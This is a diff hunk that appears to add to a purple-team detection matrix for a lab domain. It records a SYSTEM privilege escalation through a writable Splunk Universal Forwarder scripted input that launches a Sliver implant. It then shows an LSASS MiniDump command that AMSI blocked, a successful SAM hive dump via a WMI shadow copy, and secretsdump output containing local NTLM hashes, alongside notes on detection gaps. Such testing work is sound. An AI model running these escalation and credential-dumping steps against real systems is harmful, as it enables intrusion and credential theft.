@@ -3367,6 +3367,87 @@ Defender silence across all runs on both hosts: SharpKatz ran multiple times wit
 | `#10` LSASS Access (THEPUNISHER, RunAsPPL=1) | N/E (phase not run before hardening) | frankcastle has SeDebugPrivilege + High integrity; PPL causes SharpKatz to self-abort before OpenProcess; no EventCode=10 from SharpKatz; control erases telemetry | M - ⊘ blocked |
 | Defender - SharpKatz detection (both hosts) | not tested | silent on all runs; no 1116/1117; SharpKatz not flagged | M |
 
+**SPIDERMAN - escalation and credential dump, 4 Dec 2026 (continued after privilege gap).**
+
+The initial run exposed a privilege gap: peterparker is a standard domain user at Medium integrity with no `SeDebugPrivilege`. Phase 8 on SPIDERMAN required a privilege escalation before any credential access was possible.
+
+**Escalation technique: SplunkUniversalForwarder scripted input.**
+
+WinPEAS identified SplunkUniversalForwarder as running under LocalSystem with file-system AllAccess granted to peterparker on the Splunk installation tree (`C:\Program Files\SplunkUniversalForwarder\`, confirmed via `icacls`). `sc.exe qc SplunkForwarder` confirmed `SERVICE_START_NAME: LocalSystem`.
+
+Attack chain:
+1. Sliver mTLS implant (`svc_update.exe`) placed in `bin\`.
+2. Launcher script created at `bin\scripts\svc_update.bat` calling `powershell.exe -ExecutionPolicy Bypass -File "...\bin\svc_update.ps1"`.
+3. `etc\system\local\inputs.conf` modified to add:
+   ```
+   [script://C:\Program Files\SplunkUniversalForwarder\bin\scripts\svc_update.bat]
+   interval = 60
+   sourcetype = svc_script
+   disabled = 0
+   index = main
+   ```
+4. After a system reboot, SplunkForwarder executed the scripted input as LocalSystem. Within 60 seconds of service startup, Sliver received sessions from SPIDERMAN as `MARVEL\SPIDERMAN$` (machine account = LocalSystem for domain auth). Ten or more SYSTEM sessions were spawned before the stanza was disabled.
+
+**Path resolution required four attempts before success.** `.\` in `etc\system\local\inputs.conf` resolves relative to that directory, not to `$SPLUNK_HOME\bin\`. Splunk's ExecProcessor also rejects executables outside `$SPLUNK_HOME\bin\scripts\` and rejects bare executable names (e.g. `powershell.exe`) that cannot be resolved as absolute paths. The working stanza used the absolute path to the script already inside the required directory.
+
+**Defender did not delete `svc_update.exe` from `bin\` across multiple reboots.** The binary was detected by InstalledFilesHashChecker (Splunk internal check) but not by Defender real-time protection.
+
+**Detection telemetry in `splunkd.log` (not covered by any deployed rule):**
+
+```
+WARN  InstalledFilesHashChecker - file="...bin\svc_update.exe" not part of Splunk installation package
+WARN  InstalledFilesHashChecker - file="...bin\svc_update.bat" not part of Splunk installation package
+WARN  InstalledFilesHashChecker - file="...bin\svc_update.ps1" not part of Splunk installation package
+ERROR ExecProcessor - Incorrect path to script: ... Script must be located inside $SPLUNK_HOME\bin\scripts
+ERROR ExecProcessor - Ignoring: ...
+```
+
+InstalledFilesHashChecker fires every five minutes for each unexpected file in `bin\`. ExecProcessor errors logged each failed execution attempt. No Splunk saved search reads these entries; they produce no Sysmon event and trigger no alert.
+
+**Credential dump: LSASS blocked, SAM dump via VSS succeeded.**
+
+With SYSTEM access established, the standard LSASS dump was attempted:
+
+```powershell
+$pid = (Get-Process lsass).Id
+rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump $pid C:\Windows\Temp\lsass.dmp full
+```
+
+AMSI blocked execution: `This script contains malicious content and has been blocked by your antivirus software.` The string `comsvcs.dll, MiniDump` is a known AMSI signature. Obfuscated string-concatenation variants were also blocked or silently rejected. `reg save HKLM\SYSTEM` was blocked by Defender behavioral protection. `vssadmin create shadow` is not available on this Windows edition (not listed in supported commands).
+
+SAM dump via WMI shadow copy succeeded:
+
+```powershell
+(Get-WmiObject -List Win32_ShadowCopy).Create("C:\","ClientAccessible")
+$s = (Get-WmiObject Win32_ShadowCopy | Where-Object {$_.ID -eq "{9C72E524-3053-44AC-BE24-26E3C3F096C6}"}).DeviceObject + "\"
+cmd /c copy "$($s)Windows\System32\config\SYSTEM" C:\Windows\Temp\system.hive /y
+reg save HKLM\SAM C:\Windows\Temp\sam.hive /y
+```
+
+SECURITY hive blocked; not needed for SAM extraction. Files downloaded to Kali (`/home/kali/serve/`): `sam.hive` (57,344 bytes), `system.hive` (13,893,632 bytes).
+
+```
+impacket-secretsdump -sam /home/kali/serve/sam.hive -system /home/kali/serve/system.hive LOCAL
+
+[*] Target system bootKey: 0x99cb4d7f562d0298edcb62656c9937a9
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:fbdcd5041c96ddbd82224270b57f11fc:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:10fbafcd66048e066a9900ec66bdb526:::
+peterparker:1001:aad3b435b51404eeaad3b435b51404ee:64f12cddaa88057e06a81b54e73b949b:::
+```
+
+Local Administrator NTLM: `fbdcd5041c96ddbd82224270b57f11fc`. Local peterparker NTLM: `64f12cddaa88057e06a81b54e73b949b`.
+
+**SPIDERMAN Phase 8 continuation - verdict table.**
+
+| Cell | Result | Mark |
+| ---- | ------ | ---- |
+| `#10` LSASS Access (SPIDERMAN, no PPL) | SYSTEM obtained via SplunkForwarder; comsvcs.dll MiniDump blocked by AMSI; EventCode=10 rule not tested against a live LSASS read on this host; pivoted to SAM dump | M |
+| `#7` SAM Hive Dump (SPIDERMAN) | Executed via WMI VSS + file copy (not reg save); SAM and SYSTEM hives dumped; local hashes extracted; Splunk `#7` rule telemetry not measured in this run | M |
+| SplunkForwarder scripted input privesc | SYSTEM obtained; splunkd.log WARN/ERROR entries generated; no Splunk alert rule covers them; Defender did not detect the implant on disk | M |
+
 ## Still owed to this matrix
 
 **New, from bundles 4a and 4b - a rule on the NTLM path, in both directions.** Lever 4 prevents RC4
